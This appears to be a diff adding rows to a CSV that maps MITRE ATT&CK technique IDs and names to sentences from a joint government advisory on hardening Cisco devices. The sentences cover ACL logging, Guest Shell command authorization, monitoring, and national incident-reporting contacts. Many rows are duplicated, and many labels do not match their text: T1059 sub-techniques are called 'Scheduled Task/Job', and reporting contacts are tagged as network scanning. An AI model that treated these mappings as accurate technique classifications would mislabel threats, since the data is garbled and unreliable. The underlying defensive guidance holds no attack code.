+T1090,Proxy,steer traffic toward non-standard GRE/IPsec endpoints,38,True,True
+T1090,Proxy,unexpected next hops,38,True,True
+T1090,Proxy,steer traffic toward non-standard GRE/IPsec endpoints,38,True,True
+T1090,Proxy,unexpected next hops,38,True,True
+T1090,Proxy,steer traffic toward non-standard GRE/IPsec endpoints,38,True,True
+T1090,Proxy,unexpected next hops,38,True,True
+T1090,Proxy,steer traffic toward non-standard GRE/IPsec endpoints,38,True,True
+T1059.001,Scheduled Task/Job: Scheduled Task/Job Creation,"Disable outbound connections from the VTYs (e.g., transport output none).",39,True,True
+T1059.003,Scheduled Task/Job: Scheduled Task/Job Modification,Monitor for any changes to this setting.,39,True,True
+T1059.004,Scheduled Task/Job: Scheduled Task/Job Deletion,Ensure a final deny any any log line is added to all configured ACLs.,39,True,True
+T1059.005,Scheduled Task/Job: Scheduled Task/Job Creation,Audit for unexpected enablement of IOS XR host SSH (sshd_operns) on TCP/57722.,39,True,True
+T1059.006,Scheduled Task/Job: Scheduled Task/Job Execution,Ensure a final deny any any log line is added to all configured ACLs.,39,True,True
+T1059.007,Scheduled Task/Job: Scheduled Task/Job Modification,Ensure a final deny any any log line is added to all configured ACLs.,39,True,True
+T1059.008,Scheduled Task/Job: Scheduled Task/Job Deletion,Ensure a final deny any any log line is added to all configured ACLs.,39,True,True
+T1059.009,Scheduled Task/Job: Scheduled Task/Job Creation,Ensure a final deny any any log line is added to all configured ACLs.,39,True,True
+T1059.010,Scheduled Task/Job: Scheduled Task/Job Execution,Ensure a final deny any any log line is added to all configured ACLs.,39,True,True
+T1059.011,Scheduled Task/Job: Scheduled Task/Job Modification,Ensure a final deny any any log line is added to all configured ACLs.,39,True,True
+T1059.012,Scheduled Task/Job: Scheduled Task/Job Deletion,Ensure a final deny any any log line is added to all configured ACLs.,39,True,True
+T1552.004,Abuse Elevation of Privilege,"Enforce AAA command authorization (TACACS+/RADIUS) so only approved roles can run guestshell enable, guestshell run bash (IOS XE), run guestshell (NX-OS), guestshell disable/destroy, chvrf, dohost, or IOx-related commands.",40,True,True
+T1059.001,Command and Control,"Forward container logs (e.g., journald/systemd inside Guest Shell) to your SIEM.",40,True,True
+T1059.001,Scheduled Task/Job,"Perform periodic inventories and integrity checks of device storage (e.g., bootflash:) to detect unexpected files created from the container.",41,True,True
+T1059,Scheduled Task/Job,"Consider Cisco Embedded Event Manager (EEM) policies that snapshot state (running processes, container filesystem, storage listings) when these events occur.",41,True,True
+T1059.001,Scheduled Task/Job: Windows,Performing Out-of-Band Network Management,42,True,True
+T1059,Scheduled Task/Job,Performing Out-of-Band Network Management,42,True,True
+T1210,Exploit Public-Facing Application,Cisco Smart Install Protocol Misuse,42,True,True
+T1210,Exploit Public-Facing Application,Cisco Password Types: Best Practices,42,True,True
+T1210,Exploit Public-Facing Application,Cisco Password Types: Best Practices,42,True,True
+T1210,Exploit Public-Facing Application,Cisco Smart Install Protocol Misuse,42,True,True
+T1210,Exploit Public-Facing Application,Cisco Smart Install Protocol Misuse,42,True,True
+T1210,Exploit Public-Facing Application,Cisco Password Types: Best Practices,42,True,True
+T1210,Exploit Public-Facing Application,Cisco Password Types: Best Practices,42,True,True
+T1210,Exploit Public-Facing Application,Cisco Smart Install Protocol Misuse,42,True,True
+T1210,Exploit Public-Facing Application,Cisco Smart Install Protocol Misuse,42,True,True
+T1210,Exploit Public-Facing Application,Cisco Password Types: Best Practices,42,True,True
+T1059.001,Stealing Web Credentials,"APT actors’ tactics, techniques, and procedures (TTPs) used to conduct initial access and/or lateral movement;",44,True,True
+T1059,Stealing Web Credentials,"APT actors’ tactics, techniques, and procedures (TTPs) used to conduct initial access and/or lateral movement;",44,True,True
+T1059.002,Stealing Web Credentials,"APT actors’ tactics, techniques, and procedures (TTPs) used to conduct initial access and/or lateral movement;",44,True,True
+T1059.003,Stealing Web Credentials,"APT actors’ tactics, techniques, and procedures (TTPs) used to conduct initial access and/or lateral movement;",44,True,True
+T1059.004,Stealing Web Credentials,"APT actors’ tactics, techniques, and procedures (TTPs) used to conduct initial access and/or lateral movement;",44,True,True
+T1059.005,Stealing Web Credentials,"APT actors’ tactics, techniques, and procedures (TTPs) used to conduct initial access and/or lateral movement;",44,True,True
+T1059.006,Stealing Web Credentials,"APT actors’ tactics, techniques, and procedures (TTPs) used to conduct initial access and/or lateral movement;",44,True,True
+T1059.007,Stealing Web Credentials,"APT actors’ tactics, techniques, and procedures (TTPs) used to conduct initial access and/or lateral movement;",44,True,True
+T1059.008,Stealing Web Credentials,"APT actors’ tactics, techniques, and procedures (TTPs) used to conduct initial access and/or lateral movement;",44,True,True
+T1059.009,Stealing Web Credentials,"APT actors’ tactics, techniques, and procedures (TTPs) used to conduct initial access and/or lateral movement;",44,True,True
+T1059.010,Stealing Web Credentials,"APT actors’ tactics, techniques, and procedures (TTPs) used to conduct initial access and/or lateral movement;",44,True,True
+T1059.011,Stealing Web Credentials,"APT actors’ tactics, techniques, and procedures (TTPs) used to conduct initial access and/or lateral movement;",44,True,True
+T1059.001,Scheduled Task/Job,UK organizations should report significant cyber security incidents via https://report.ncsc.gov.uk/ (monitored 24/7).,45,True,True
+T1059,Scheduled Task/Job,Australian organizations  Visit cyber.gov.au or call 1300 292 371 (1300 CYBER 1) to report cybersecurity incidents and access alerts and advisories.,45,True,True
+T1059,Scheduled Task/Job,Canadian organizations  Report incidents by emailing CCCS at contact@cyber.gc.ca.,45,True,True
+T1059,Scheduled Task/Job,New Zealand organizations  New Zealand National Cyber Security Centre (NCSC-NZ): info@ncsc.govt.nz.,45,True,True
+T1059,Scheduled Task/Job,UK organizations should report significant cyber security incidents via https://report.ncsc.gov.uk/ (monitored 24/7).,45,True,True
+T1046,Network Service Scanning,Czech Republic organizations  National Cyber and Information Security Agency (NÚKIB): cert.incident@nukib.gov.cz.,46,True,True
+T1046,Network Service Scanning,Finnish organizations  Finnish Security and Intelligence Service (SUPO): https://supo.fi/en/contact,46,True,True
+T1046,Network Service Scanning,"Germany organizations  Bundesnachrichtendienst (BND): Media Relations / Press Desk: +49 30 20 45 36 30, pressestelle@bnd.bund.de",46,True,True
+T1046,Network Service Scanning,Italian organizations  Italian External Intelligence and Security Agency (AISE): Visit https://www.sicurezzanazionale.gov.it/chi-siamo/organizzazione/aise.,46,True,True
+T1046,Network Service Scanning,Japanese organizations  National Cybersecurity Office (NCO): first-team@cyber.go.jp,46,True,True
+T1046,Network Service Scanning,Polish organizations  Polish Foreign Intelligence Agency (AW): CTIteam@aw.gov.pl,46,True,True
